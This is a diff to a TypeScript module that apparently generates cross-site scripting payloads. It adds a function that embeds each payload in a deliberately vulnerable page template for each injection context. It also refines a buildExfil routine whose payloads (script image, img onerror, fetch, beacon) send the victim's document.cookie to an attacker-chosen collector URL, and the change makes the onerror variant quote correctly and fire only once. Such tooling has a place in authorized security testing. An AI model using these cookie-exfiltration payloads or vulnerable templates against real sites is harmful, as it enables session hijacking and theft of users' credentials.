@@ -129,6 +129,41 @@ export function generatePayloads(context: XssContext): Payload[] {
   return TABLE[context] ?? HTML;
 }
 
+/**
+ * A minimal vulnerable page with the payload reflected in that context: a payload made for an
+ * attribute or a script does nothing on its own.
+ */
+export function inPage(context: XssContext, payload: string): string {
+  switch (context) {
+    case 'attr-double':
+      return `<input value="${payload}">`;
+    case 'attr-single':
+      return `<input value='${payload}'>`;
+    case 'attr-unquoted':
+      return `<input value=${payload}>`;
+    case 'tag':
+      return `<input ${payload}>`;
+    case 'event-handler':
+      return `<img src=x onerror="${payload}">`;
+    case 'url':
+      return `<iframe src="${payload}"></iframe>`;
+    case 'js':
+      return `<script>${payload}</script>`;
+    case 'js-string-double':
+      return `<script>var x="${payload}";</script>`;
+    case 'js-string-single':
+      return `<script>var x='${payload}';</script>`;
+    case 'js-string-template':
+      return `<script>var x=\`${payload}\`;</script>`;
+    case 'comment':
+      return `<!-- ${payload} -->`;
+    case 'css':
+      return `<style>${payload}</style>`;
+    case 'html':
+      return payload;
+  }
+}
+
 /** Trim a collector URL and choose the right query separator. */
 function sep(url: string): string {
   return url.includes('?') ? '&' : '?';
@@ -145,7 +180,12 @@ export function buildExfil(rawUrl: string): ExfilPayload[] {
   const q = `"${url}${s}c="+encodeURIComponent(document.cookie)`;
   return [
     { form: 'imgScript', payload: `<script>new Image().src=${q}</script>` },
-    { form: 'imgOnerror', payload: `<img src=x onerror="this.src=${q}">` },
+    // Single quotes: the attribute is double-quoted. And once only: a collector does not answer
+    // with an image, so without onerror=null the failure would send again, forever.
+    {
+      form: 'imgOnerror',
+      payload: `<img src=x onerror="this.onerror=null;this.src=${q.replaceAll('"', "'")}">`,
+    },
     { form: 'fetch', payload: `<script>fetch(${q})</script>` },
     {
       form: 'beacon',
